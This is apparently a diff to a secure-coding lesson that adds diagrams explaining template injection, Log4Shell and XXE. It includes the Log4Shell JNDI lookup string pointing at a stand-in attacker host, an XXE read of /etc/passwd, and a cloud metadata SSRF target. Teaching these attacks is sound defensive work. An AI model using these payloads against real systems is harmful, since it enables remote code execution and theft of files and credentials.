@@ -40,6 +40,18 @@ TEMPLATE = "Welcome, {{ name }}!"   # fixed at deploy time, reviewed like code
 render_template_string(TEMPLATE, name=user_supplied_name)
 ```
 
+```mermaid
+flowchart TD
+    A["User input reaches a render call"] --> B{"Does input become<br/>the template source itself?"}
+    B -->|"No, input is a variable"| C["render_template(file, name=input)"]
+    C --> D["Fixed template compiled once,<br/>input substituted as escaped data"]
+    B -->|"Yes, input is compiled as a template"| E["render_template_string(input)"]
+    E --> F["Input parsed as template syntax"]
+    F --> G["Attacker expression evaluates,<br/>can escalate to RCE"]
+```
+
+*Whether user input lands as a variable or as the template source itself is what separates safe substitution from SSTI.*
+
 Two related variants worth naming even though they're outside this lesson's four headline topics: **expression language injection** in the Java world (OGNL in Struts2 — CVE-2017-5638 — or SpEL in Spring) is SSTI's cousin, where a framework evaluates an EL expression built from request data instead of a template per se; and **client-side template injection (CSTI)** happens when an Angular/Vue template string is built from user input in the browser, giving script execution inside the framework's own expression syntax rather than raw HTML — a variant worth checking for if the frontend does any dynamic template compilation (e.g., `$compile` in AngularJS) on user-supplied strings.
 
 **NoSQL / structured-query operator injection.** Because MongoDB queries are objects (BSON), not concatenated strings, teams often assume "we're not vulnerable to injection, we use Mongo." But if a JSON request body is deserialized directly into a filter object without restricting which keys are allowed, the attacker controls operators, not just values:
@@ -73,6 +85,22 @@ db.users.findOne(buildFilter(req.body));
 
 The canonical, industry-defining example of a *log formatter itself* being a full interpreter is Log4Shell (CVE-2021-44228): Log4j's message-lookup syntax (`${jndi:ldap://attacker.example/x}`) was expanded even when it appeared inside attacker-controlled *content* being logged — a request header, a username, a chat message — with no attacker access to application code required. The mere act of logging a string triggered a remote class load and RCE. The lesson generalizes past Java: any logging or templating library that supports interpolation/lookup syntax over message content is a live interpreter, and "we're just writing it to a log file" is not a safety argument.
 
+```mermaid
+sequenceDiagram
+    participant Attacker
+    participant App as Application
+    participant Logger as Log4j formatter
+    participant LDAP as Attacker LDAP server
+    Attacker->>App: Send header containing ${jndi:ldap://attacker.example/x}
+    App->>Logger: logger.info(header value)
+    Logger->>Logger: Expand lookup syntax found in message content
+    Logger->>LDAP: Fetch remote class via JNDI
+    LDAP-->>Logger: Malicious class definition
+    Logger->>App: Load and execute class, RCE
+```
+
+*The formatter resolves the lookup at write time, so the string never needs to be read or displayed for code to run.*
+
 Both variants share the same fix shape: strip or escape control characters before a string enters the log call, and disable the logger's own interpolation feature regardless of whether you think you're using it.
 
 ```python
@@ -100,6 +128,22 @@ logger.info("Failed login for user=%s", safe_username)
 ```
 
 A parser with external entities enabled substitutes the file's contents into `&xxe;`, and if that parsed document (or an error containing it) is ever reflected back, the attacker has arbitrary local file disclosure. `SYSTEM "http://169.254.169.254/latest/meta-data/"` turns the same primitive into SSRF against a cloud metadata endpoint. A crafted entity that expands into itself recursively ("billion laughs") is a denial-of-service. The trap is that XML shows up in places nobody labels "an XML feature": SOAP clients, RSS/Atom ingestion, SVG image uploads (SVG is XML), SAML assertions, and Office documents — `.docx`/`.xlsx`/`.pptx`/`.odt` are all ZIP archives full of XML, so a "parse the uploaded spreadsheet" feature is an XML parsing feature whether anyone thought of it that way or not.
+
+```mermaid
+sequenceDiagram
+    participant Attacker
+    participant App as Application
+    participant Parser as XML parser
+    participant FS as Local filesystem
+    Attacker->>App: Upload XML with DOCTYPE SYSTEM file entity
+    App->>Parser: parse(untrusted_file)
+    Parser->>FS: Resolve external entity, read file:///etc/passwd
+    FS-->>Parser: File contents
+    Parser-->>App: Parsed document containing file contents
+    App-->>Attacker: Response reflects parsed document
+```
+
+*The parser fetches the file during parsing itself, before any application code ever inspects the "data".*
 
 The fix is a parser-configuration change, applied at every construction site, not a content sanitizer:
 
